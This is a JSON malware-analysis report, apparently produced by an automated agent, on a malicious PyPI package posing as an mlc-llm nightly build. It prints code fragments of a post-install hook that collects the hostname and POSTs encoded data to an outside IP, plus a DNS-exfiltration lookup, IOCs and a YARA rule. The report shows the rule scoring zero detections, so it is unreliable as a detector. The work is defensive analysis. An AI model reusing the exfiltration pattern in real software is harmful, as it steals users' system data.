@@ -1,0 +1,214 @@
+{
+  "package": {
+    "name": "mlc-llm-nightly-cu123",
+    "version": "9.9.9",
+    "sha256": "734e73caea9f896cd6125822f6df120d96f0fc4de4b940df68023be2243eb2b6",
+    "files_count": 12
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "byted_dast",
+    "behavior_type": "stealer",
+    "confidence": "medium",
+    "sources": [
+      "giống mẫu 2024-11-05-nerst-v99.7",
+      "giống mẫu 2024-11-05-nurst-v99.7",
+      "giống mẫu 2024-11-06-macque-v99.7"
+    ]
+  },
+  "behaviors": [
+    {
+      "description": "Gửi hostname ra ngoài qua URL",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 88,
+        "snippet": "url = \"https://ip.me\""
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    },
+    {
+      "description": "Kết nối đến IP không xác định",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55,
+        "snippet": "req = urllib.request.Request(\"http://64.23.141.119:8080/z\", data=b64encode(data), method=\"POST\")"
+      },
+      "evidence_ids": [
+        "E5",
+        "E6"
+      ]
+    },
+    {
+      "description": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 12,
+        "snippet": "hostname = socket.gethostname()"
+      },
+      "evidence_ids": [
+        "E10"
+      ]
+    },
+    {
+      "description": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 56,
+        "snippet": "with urllib.request.urlopen(req):"
+      },
+      "evidence_ids": [
+        "E11"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "http://64.23.141.119:8080/z",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      }
+    },
+    {
+      "type": "ip",
+      "value": "64.23.141.119",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 55
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "url",
+      "value": "https://ip.me",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 88
+      }
+    },
+    {
+      "type": "domain",
+      "value": "ip.me",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "src/pipofftheoldblock/run.py",
+        "line": 88
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: setup.py cmdclass PostInstallScript (dòng 6) chạy mã khi cài gói PyPI mlc-llm-nightly-cu123==9.9.9",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "guarddog_scan: rule threat-network-exfil-sysinfo tại src/pipofftheoldblock/run.py:12",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_byted_dast\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"734e73caea9f896cd6125822f6df120d96f0fc4de4b940df68023be2243eb2b6\"\n        package = \"mlc-llm-nightly-cu123==9.9.9\"\n        behavior = \"stealer\"\n    strings:\n        $ioc0 = \"http://64.23.141.119:8080/z\" ascii wide nocase\n        $ioc0_b64 = \"http://64.23.141.119:8080/z\" base64\n        $ioc1 = \"64.23.141.119\" ascii wide nocase\n        $ioc1_b64 = \"64.23.141.119\" base64\n        $ioc2 = \"https://ip.me\" ascii wide nocase\n        $ioc2_b64 = \"https://ip.me\" base64\n        $code0 = \"hostname = socket.gethostname()\" ascii\n        $code1 = \"with urllib.request.urlopen(req):\" ascii\n        $code2 = \"result = subprocess.run(command, text=True, capture_output=True,\" ascii\n        $code3 = \"socket.gethostbyname(p + \\\".ns.depcon.buzz\\\")\" ascii\n        $api0 = \"subprocess.run\" ascii\n        $api1 = \"urlopen(\" ascii\n        $api2 = \"os.environ\" ascii\n        $api3 = \"cmdclass\" ascii\n    condition:\n        filesize < 2MB and ((any of ($ioc*) or 2 of ($code*)) and 1 of ($api*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule GuardDog threat-network-exfil-sysinfo"
+  ],
+  "stats": {
+    "steps": 7,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 16970,
+    "seconds": 144.47,
+    "ram_peak_mb": 419.6,
+    "ram_agent_peak_mb": 87.1,
+    "ram_source": "psutil",
+    "llm_ram_mb": 5217.1,
+    "llm_vram_mb": 0.0,
+    "iocs_duplicate": 1,
+    "attack_added": 2,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 1,
+    "final_revisions": 1,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "verify_targets": 2,
+    "verify": "before_final",
+    "verdict_before_check": "suspicious",
+    "check": {
+      "data": "Gửi dữ liệu qua URL",
+      "destination": "http://64.23.141.119:8080/z, https://ip.me",
+      "fits_purpose": "False"
+    },
+    "model_verdict": "suspicious",
+    "early_decision": "triage high + rule GuardDog threat-network-exfil-sysinfo",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 21,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "byted_dast",
+      "meets_target": false,
+      "ioc_only": {
+        "tpr": 0.0,
+        "fpr": 0.0,
+        "tpr_other": 0.0
+      },
+      "ms": 285
+    },
+    "package_subdir": "tmp/tmph__9otkb/mlc-llm-nightly-cu123/mlc_llm_nightly_cu123-9.9.9"
+  },
+  "log_file": "eval/results/20261230_024249_moi-200/logs/20261230_041132_089493_2025-01-19-mlc-llm-nightly-cu123-v9.9.9.jsonl"
+}
